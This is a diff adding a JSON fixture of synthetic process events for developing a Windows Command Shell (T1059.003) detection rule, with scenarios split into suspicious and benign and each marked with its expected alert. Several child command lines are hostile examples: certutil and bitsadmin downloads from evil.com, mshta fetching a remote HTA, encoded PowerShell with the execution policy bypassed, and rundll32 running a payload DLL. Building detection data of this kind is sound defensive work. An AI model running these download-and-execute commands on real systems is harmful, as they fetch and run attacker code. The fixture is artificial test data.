@@ -1,0 +1,300 @@
+{
+  "dataset_id": "p5_2_dev_windows_command_shell_v1",
+  "description": "Synthetic development scenarios for T1059.003 Windows Command Shell detection rule.",
+  "technique_id": "T1059.003",
+  "technique_name": "Windows Command Shell",
+  "tactic_id": "TA0002",
+  "tactic_name": "Execution",
+  "created": "2026-11-29",
+  "event_count": 23,
+  "suspicious_scenarios": [
+    {
+      "scenario_id": "sus-001",
+      "description": "WINWORD.EXE spawns cmd.exe with certutil download",
+      "parent": {
+        "name": "WINWORD.EXE",
+        "pid": 1001,
+        "host": "host-a",
+        "command_line": "WINWORD.EXE /safe",
+        "event_id": "evt-sus-001-parent",
+        "process_guid": "{22222222-2222-2222-2222-222222222222}"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 2001,
+        "ppid": 1001,
+        "host": "host-a",
+        "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
+        "event_id": "evt-sus-001-child",
+        "process_guid": "{11111111-1111-1111-1111-111111111111}",
+        "parent_process_guid": "{22222222-2222-2222-2222-222222222222}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": [
+        "certutil_download"
+      ],
+      "mitre_technique": "T1059.003",
+      "mitre_tactic": "TA0002"
+    },
+    {
+      "scenario_id": "sus-002",
+      "description": "EXCEL.EXE spawns cmd.exe with bitsadmin download",
+      "parent": {
+        "name": "EXCEL.EXE",
+        "pid": 1002,
+        "host": "host-a",
+        "command_line": "EXCEL.EXE /automation",
+        "event_id": "evt-sus-002-parent",
+        "process_guid": "{22222222-2222-2222-2222-222222222223}"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 2002,
+        "ppid": 1002,
+        "host": "host-a",
+        "command_line": "cmd.exe /c bitsadmin /transfer myJob http://evil.com/file.exe C:\\file.exe",
+        "event_id": "evt-sus-002-child",
+        "process_guid": "{11111111-1111-1111-1111-111111111112}",
+        "parent_process_guid": "{22222222-2222-2222-2222-222222222223}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": [
+        "bitsadmin_download"
+      ],
+      "mitre_technique": "T1059.003",
+      "mitre_tactic": "TA0002"
+    },
+    {
+      "scenario_id": "sus-003",
+      "description": "wscript.exe spawns cmd.exe with PowerShell execution",
+      "parent": {
+        "name": "wscript.exe",
+        "pid": 1003,
+        "host": "host-b",
+        "command_line": "wscript.exe /e:JScript script.js",
+        "event_id": "evt-sus-003-parent",
+        "process_guid": "{22222222-2222-2222-2222-222222222224}"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 2003,
+        "ppid": 1003,
+        "host": "host-b",
+        "command_line": "cmd.exe /c powershell -ExecutionPolicy Bypass -EncodedCommand SQBuAGwAbwBhAGQA",
+        "event_id": "evt-sus-003-child",
+        "process_guid": "{11111111-1111-1111-1111-111111111113}",
+        "parent_process_guid": "{22222222-2222-2222-2222-222222222224}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": [
+        "powershell_encoded"
+      ],
+      "mitre_technique": "T1059.003",
+      "mitre_tactic": "TA0002"
+    },
+    {
+      "scenario_id": "sus-004",
+      "description": "cmd.exe with mshta execution chain from suspicious parent",
+      "parent": {
+        "name": "WINWORD.EXE",
+        "pid": 1004,
+        "host": "host-c",
+        "command_line": "WINWORD.EXE /document",
+        "event_id": "evt-sus-004-parent",
+        "process_guid": "{22222222-2222-2222-2222-222222222225}"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 2004,
+        "ppid": 1004,
+        "host": "host-c",
+        "command_line": "cmd.exe /c mshta http://evil.com/hta.hta",
+        "event_id": "evt-sus-004-child",
+        "process_guid": "{11111111-1111-1111-1111-111111111114}",
+        "parent_process_guid": "{22222222-2222-2222-2222-222222222225}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": [
+        "mshta_execution"
+      ],
+      "mitre_technique": "T1059.003",
+      "mitre_tactic": "TA0002"
+    },
+    {
+      "scenario_id": "sus-005",
+      "description": "cmd.exe with rundll32 execution chain",
+      "parent": {
+        "name": "EXCEL.EXE",
+        "pid": 1005,
+        "host": "host-d",
+        "command_line": "EXCEL.EXE /template",
+        "event_id": "evt-sus-005-parent",
+        "process_guid": "{22222222-2222-2222-2222-222222222226}"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 2005,
+        "ppid": 1005,
+        "host": "host-d",
+        "command_line": "cmd.exe /c rundll32.exe C:\\temp\\payload.dll,EntryPoint",
+        "event_id": "evt-sus-005-child",
+        "process_guid": "{11111111-1111-1111-1111-111111111115}",
+        "parent_process_guid": "{22222222-2222-2222-2222-222222222226}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": [
+        "rundll32_execution"
+      ],
+      "mitre_technique": "T1059.003",
+      "mitre_tactic": "TA0002"
+    }
+  ],
+  "benign_scenarios": [
+    {
+      "scenario_id": "benign-001",
+      "description": "explorer.exe spawns cmd.exe (benign exclusion)",
+      "parent": {
+        "name": "explorer.exe",
+        "pid": 3001,
+        "host": "host-a",
+        "command_line": "explorer.exe",
+        "event_id": "evt-benign-001-parent"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 4001,
+        "ppid": 3001,
+        "host": "host-a",
+        "command_line": "cmd.exe",
+        "event_id": "evt-benign-001-child"
+      },
+      "expected_alert": false,
+      "reason": "explorer.exe is a benign exclusion"
+    },
+    {
+      "scenario_id": "benign-002",
+      "description": "cmd.exe /c echo hello (ordinary admin command)",
+      "parent": {
+        "name": "WINWORD.EXE",
+        "pid": 3002,
+        "host": "host-a",
+        "command_line": "WINWORD.EXE /document",
+        "event_id": "evt-benign-002-parent"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 4002,
+        "ppid": 3002,
+        "host": "host-a",
+        "command_line": "cmd.exe /c echo hello",
+        "event_id": "evt-benign-002-child"
+      },
+      "expected_alert": false,
+      "reason": "Ordinary administrative command with no suspicious indicators"
+    },
+    {
+      "scenario_id": "benign-003",
+      "description": "cmd.exe /k dir (ordinary admin command)",
+      "parent": {
+        "name": "explorer.exe",
+        "pid": 3003,
+        "host": "host-b",
+        "command_line": "explorer.exe",
+        "event_id": "evt-benign-003-parent"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 4003,
+        "ppid": 3003,
+        "host": "host-b",
+        "command_line": "cmd.exe /k dir C:\\Users",
+        "event_id": "evt-benign-003-child"
+      },
+      "expected_alert": false,
+      "reason": "explorer.exe benign exclusion + ordinary dir command"
+    },
+    {
+      "scenario_id": "benign-004",
+      "description": "cmd.exe /c whoami (ordinary admin command)",
+      "parent": {
+        "name": "devenv.exe",
+        "pid": 3004,
+        "host": "host-c",
+        "command_line": "devenv.exe /build",
+        "event_id": "evt-benign-004-parent"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 4004,
+        "ppid": 3004,
+        "host": "host-c",
+        "command_line": "cmd.exe /c whoami",
+        "event_id": "evt-benign-004-child"
+      },
+      "expected_alert": false,
+      "reason": "Ordinary whoami command, no suspicious indicators"
+    },
+    {
+      "scenario_id": "benign-005",
+      "description": "Suspicious parent with ordinary command line",
+      "parent": {
+        "name": "WINWORD.EXE",
+        "pid": 3005,
+        "host": "host-d",
+        "command_line": "WINWORD.EXE /safe",
+        "event_id": "evt-benign-005-parent"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 4005,
+        "ppid": 3005,
+        "host": "host-d",
+        "command_line": "cmd.exe /c dir C:\\temp",
+        "event_id": "evt-benign-005-child"
+      },
+      "expected_alert": false,
+      "reason": "Suspicious parent but ordinary command (dir) \u2014 no meaningful suspicious behavior"
+    },
+    {
+      "scenario_id": "benign-006",
+      "description": "cmd.exe with no parent context (missing PPID)",
+      "parent": null,
+      "child": {
+        "name": "cmd.exe",
+        "pid": 4006,
+        "ppid": null,
+        "host": "host-e",
+        "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
+        "event_id": "evt-benign-006-child"
+      },
+      "expected_alert": false,
+      "reason": "Missing parent context \u2014 cannot establish parent-child relationship"
+    },
+    {
+      "scenario_id": "benign-007",
+      "description": "PID reused across different hosts \u2014 no cross-host correlation",
+      "parent": {
+        "name": "WINWORD.EXE",
+        "pid": 1000,
+        "host": "host-x",
+        "command_line": "WINWORD.EXE /safe",
+        "event_id": "evt-benign-007-parent-x"
+      },
+      "child": {
+        "name": "cmd.exe",
+        "pid": 2000,
+        "ppid": 1000,
+        "host": "host-y",
+        "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
+        "event_id": "evt-benign-007-child-y"
+      },
+      "expected_alert": false,
+      "reason": "Parent and child on different hosts \u2014 cross-host correlation prohibited"
+    }
+  ]
+}
